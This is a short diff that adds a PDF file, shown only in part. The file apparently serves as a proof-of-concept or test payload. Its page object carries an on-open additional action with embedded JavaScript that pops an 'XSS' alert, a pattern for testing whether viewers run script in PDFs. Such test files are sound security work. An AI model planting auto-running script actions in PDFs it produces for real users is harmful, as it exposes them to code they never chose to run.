@@ -1,0 +1,11 @@
+%PDF-1.3
+ %����
+ 1 0 obj <</Pages 2 0 R 
+
+/Type /Catalog>>
+
+ endobj 2 0 obj <</Count 1 /Kids [3 0 R] /Type /Pages >> endobj 3 0 obj 
+
+<</AA <</O 
+
+<</JS ( try { app.alert\("XSS"\) } catch \(e\) { app.alert\(e.message\); }
